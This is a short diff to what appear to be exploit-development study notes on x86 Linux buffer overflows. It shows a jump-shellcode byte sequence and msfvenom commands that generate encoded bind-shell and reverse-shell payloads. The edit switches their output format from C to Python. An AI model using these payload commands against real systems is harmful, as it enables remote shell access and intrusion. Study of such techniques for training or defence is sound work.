@@ -45,8 +45,8 @@ Hence need \x83\xc0\x0c\xff\xe0 in payload to jump 12 characters.
 ![image](https://user-images.githubusercontent.com/55306768/70130148-9d767f80-16b2-11ea-84ad-ce83e0c95552.png)
 
 ## To get a shell payload for x86 local Linux target and avoid bad characters.
-* Shell bind tcp: `msfvenom -p linux/x86/shell_bind_tcp LPORT=4444 -f c -b "\x00\x0a\x0d\x20" -e x86/shikata_ga_nai`
-* Reverse shell payload: `msfvenom -p linux/x86/shell_reverse_tcp tcp LPORT=4444 -f c -b "\x00\x0a\x0d\x20" -e x86/shikata_ga_nai`
+* Shell bind tcp: `msfvenom -p linux/x86/shell_bind_tcp LPORT=4444 -f python -b "\x00\x0a\x0d\x20" -e x86/shikata_ga_nai`
+* Reverse shell payload: `msfvenom -p linux/x86/shell_reverse_tcp LPORT=4444 -f python -b "\x00\x0a\x0d\x20" -e x86/shikata_ga_nai`
 
 ![image](https://user-images.githubusercontent.com/55306768/70221365-c6fade00-177a-11ea-9dc8-0a7500318826.png)
 
